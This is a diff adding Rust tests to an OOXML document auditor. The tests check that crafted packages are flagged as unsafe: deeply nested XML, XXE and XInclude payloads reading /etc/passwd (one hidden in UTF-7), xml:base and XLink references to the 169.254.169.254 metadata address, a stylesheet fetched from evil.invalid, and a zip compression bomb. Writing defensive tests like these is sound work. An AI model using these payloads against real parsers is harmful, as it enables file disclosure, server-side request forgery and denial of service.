@@ -395,3 +395,168 @@ fn deterministic_mutation_fuzzer_over_ooxml_corpus_never_panics() {
         let _ = parse_drawingml_chart(&mutated, &OpcLimits::default());
     }
 }
+
+#[test]
+fn ooxml_rejects_excessive_xml_nesting_depth() {
+    let ct = br#"<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/></Types>"#;
+    let rels = br#"<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/></Relationships>"#;
+    let depth = sorane_ooxml::MAX_OPC_XML_DEPTH + 20;
+    let deep_xml = format!(
+        r#"<?xml version="1.0" encoding="UTF-8"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">{}<w:t>x</w:t>{}</w:document>"#,
+        "<a>".repeat(depth),
+        "</a>".repeat(depth)
+    );
+    let zip = build_stored_zip(&[
+        ("[Content_Types].xml", ct),
+        ("_rels/.rels", rels),
+        ("word/document.xml", deep_xml.as_bytes()),
+    ]);
+
+    let audit = audit_ooxml(&zip);
+    assert!(!audit.safe);
+    assert!(
+        audit
+            .findings
+            .iter()
+            .any(|f| f.code == OoxmlFindingCode::SizeLimitExceeded),
+        "expected SizeLimitExceeded for deep XML nesting, got: {:?}",
+        audit.findings
+    );
+    assert!(inspect_ooxml(&zip).is_err());
+    assert!(render_ooxml_html(&zip).is_err());
+}
+
+#[test]
+fn ooxml_audits_svg_override_disguised_parts_xinclude_2003_xml_base_xlink_and_utf7() {
+    let base_ct = br#"<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/></Types>"#;
+    let rels = br#"<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/></Relationships>"#;
+    let clean_doc = br#"<?xml version="1.0" encoding="UTF-8"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:r><w:t>OK</w:t></w:r></w:p></w:body></w:document>"#;
+
+    // 1. XXE hidden inside word/media/icon.svg
+    let svg_xxe = br#"<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>"#;
+    let svg_zip = build_stored_zip(&[
+        ("[Content_Types].xml", base_ct),
+        ("_rels/.rels", rels),
+        ("word/document.xml", clean_doc),
+        ("word/media/icon.svg", svg_xxe),
+    ]);
+    let svg_audit = audit_ooxml(&svg_zip);
+    assert!(!svg_audit.safe);
+    assert!(
+        svg_audit
+            .findings
+            .iter()
+            .any(|f| f.code == OoxmlFindingCode::XmlSecurityRisk
+                && f.location.as_deref() == Some("word/media/icon.svg"))
+    );
+
+    // 2. XInclude 2003 with custom prefix hidden in Content_Types-overridden custom extension part
+    let override_ct = br#"<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/><Override PartName="/custom/data.part" ContentType="application/xml"/></Types>"#;
+    let xinc_2003 = br#"<?xml version="1.0"?><root xmlns:x="http://www.w3.org/2003/XInclude"><x:include href="file:///etc/passwd"/></root>"#;
+    let override_zip = build_stored_zip(&[
+        ("[Content_Types].xml", override_ct),
+        ("_rels/.rels", rels),
+        ("word/document.xml", clean_doc),
+        ("custom/data.part", xinc_2003),
+    ]);
+    let override_audit = audit_ooxml(&override_zip);
+    assert!(!override_audit.safe);
+    assert!(
+        override_audit
+            .findings
+            .iter()
+            .any(|f| f.code == OoxmlFindingCode::XmlSecurityRisk
+                && f.location.as_deref() == Some("custom/data.part"))
+    );
+
+    // 3. Disguised UTF-7 (+/v+ variant) in arbitrary binary-looking extension
+    let utf7_disguised = b"+/v++ADw-!DOCTYPE a [<!ENTITY x SYSTEM \"file:///etc/passwd\">]+AD4-";
+    let disguised_zip = build_stored_zip(&[
+        ("[Content_Types].xml", base_ct),
+        ("_rels/.rels", rels),
+        ("word/document.xml", clean_doc),
+        ("word/media/blob.dat", utf7_disguised),
+    ]);
+    let disguised_audit = audit_ooxml(&disguised_zip);
+    assert!(!disguised_audit.safe);
+    assert!(
+        disguised_audit
+            .findings
+            .iter()
+            .any(|f| f.code == OoxmlFindingCode::XmlSecurityRisk
+                && f.location.as_deref() == Some("word/media/blob.dat"))
+    );
+
+    // 4. External xml:base, active XLink, and charref-encoded xml-stylesheet PI in document.xml
+    let hostile_refs: &[&[u8]] = &[
+        br#"<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xml:base="http://169.254.169.254/latest/"><w:body/></w:document>"#,
+        br#"<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:xlink="http://www.w3.org/1999/xlink"><w:body><a xlink:href="http://169.254.169.254/" xlink:actuate="onLoad"/></w:body></w:document>"#,
+        br#"<?xml version="1.0"?><?xml-stylesheet type="text/xsl" href="http&#x3a;//evil.invalid/a.xsl"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body/></w:document>"#,
+    ];
+    for doc_xml in hostile_refs {
+        let zip = build_stored_zip(&[
+            ("[Content_Types].xml", base_ct),
+            ("_rels/.rels", rels),
+            ("word/document.xml", doc_xml),
+        ]);
+        let report = audit_ooxml(&zip);
+        assert!(
+            !report.safe
+                && report
+                    .findings
+                    .iter()
+                    .any(|f| f.code == OoxmlFindingCode::XmlSecurityRisk),
+            "expected XmlSecurityRisk for payload {}, got: {:?}",
+            String::from_utf8_lossy(doc_xml),
+            report.findings
+        );
+    }
+
+    // 5. Benign package with PNG binary media remains safe
+    let png = [0x89u8, b'P', b'N', b'G', 0x0D, 0x0A, 0x1A, 0x0A, 0, 0, 0, 0];
+    let safe_zip = build_stored_zip(&[
+        ("[Content_Types].xml", base_ct),
+        ("_rels/.rels", rels),
+        ("word/document.xml", clean_doc),
+        ("word/media/pic.png", &png),
+    ]);
+    let safe_audit = audit_ooxml(&safe_zip);
+    assert!(
+        safe_audit.safe,
+        "benign OOXML with PNG must remain safe: {:?}",
+        safe_audit.findings
+    );
+}
+
+#[test]
+fn ooxml_rejects_high_compression_ratio_bomb_below_entry_limit() {
+    // 2 MiB of zeros (below 16 MiB max_entry_bytes) compresses > 100:1.
+    let raw_zeros = vec![0u8; 2 * 1024 * 1024];
+    let deflated = miniz_oxide::deflate::compress_to_vec(&raw_zeros, 6);
+    assert!(raw_zeros.len() > deflated.len() * sorane_ooxml::MAX_OPC_COMPRESSION_RATIO);
+
+    let ct = br#"<?xml version="1.0" encoding="UTF-8"?>
+<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+  <Default Extension="xml" ContentType="application/xml"/>
+</Types>"#;
+
+    let bomb = build_zip_with_method(&[
+        ("[Content_Types].xml", ct, 0, ct.len() as u32),
+        ("word/document.xml", &deflated, 8, raw_zeros.len() as u32),
+    ]);
+
+    let audit = audit_ooxml(&bomb);
+    assert!(
+        !audit.safe,
+        "high compression ratio OOXML bomb must fail audit"
+    );
+    assert!(
+        audit
+            .findings
+            .iter()
+            .any(|f| f.code == OoxmlFindingCode::SizeLimitExceeded),
+        "expected SizeLimitExceeded, got: {:?}",
+        audit.findings
+    );
+    assert!(render_ooxml_html(&bomb).is_err());
+}
